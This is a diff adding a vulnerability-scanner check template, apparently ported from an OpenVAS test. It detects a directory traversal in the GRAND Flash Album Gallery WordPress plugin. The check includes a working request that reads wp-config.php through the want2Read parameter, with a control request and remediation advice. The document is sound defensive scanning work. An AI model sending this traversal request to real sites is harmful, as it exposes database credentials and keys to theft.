@@ -1,0 +1,111 @@
+# WordPress GRAND Flash Album Gallery 0.55 admin/news.php want2Read file disclosure (no CVE)
+#
+# wp-content/plugins/flash-album-gallery/admin/news.php reads the file named by the want2Read POST parameter without
+# sanitising it, so want2Read=../../../../wp-config.php returns the WordPress configuration.
+#
+# Detection (QoD 75): the request of the NVT must answer 200 with the DB_NAME, DB_USER, DB_PASSWORD and AUTH_KEY
+# constants of wp-config.php. Control: the same request for a file name that cannot exist must not return them, so
+# catch-all servers are not reported. The reply is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_grand_fia_gallery_plugin_dir_trav_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: nonexistent-file control.
+uid: c4be88fb-1b63-43ee-9f92-91693f26e645
+name: "WordPress GRAND Flash Album Gallery news.php local file disclosure"
+description: |
+  The GRAND Flash Album Gallery plugin 0.55 for WordPress reads the file named in the want2Read parameter of
+  admin/news.php without sanitising it, which lets anyone read local files, including wp-config.php, with a
+  directory traversal.
+
+  This check posts want2Read set to a traversal to wp-config.php to the plugin's admin/news.php under the web root,
+  /wordpress and /wp, and reports the plugin when the reply holds the DB_NAME, DB_USER, DB_PASSWORD and AUTH_KEY
+  constants. The same request for a file that cannot exist must not return them, so catch-all servers are not
+  reported. The configuration content is not included in the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, flash-album-gallery, lfi, file-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: probe
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/wp-content/plugins/flash-album-gallery/admin/news.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "want2Read=..%2F..%2F..%2F..%2Fwp-config.php&submit=submit"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: r.status == 200 && stridx(b, "DB_NAME") >= 0 && stridx(b, "DB_USER") >= 0 && stridx(b, "DB_PASSWORD") >= 0 && stridx(b, "AUTH_KEY") >= 0 }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/wp-content/plugins/flash-album-gallery/admin/news.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "want2Read=..%2F..%2F..%2F..%2F{{g.ctl}}.php&submit=submit"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && stridx(b, "DB_NAME") < 0 && stridx(b, "DB_PASSWORD") < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress GRAND Flash Album Gallery news.php local file disclosure"
+        description: "The want2Read parameter of the GRAND Flash Album Gallery news.php returned the WordPress configuration file (wp-config.php constants) through a directory traversal, while the same request for a file that does not exist did not."
+        remediation: "Remove or update the GRAND Flash Album Gallery plugin and change the database credentials and keys in wp-config.php, as they may have been read."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/wp-content/plugins/flash-album-gallery/admin/news.php with want2Read=../../../../wp-config.php returned the DB_NAME, DB_USER, DB_PASSWORD and AUTH_KEY constants"
+      stop: true
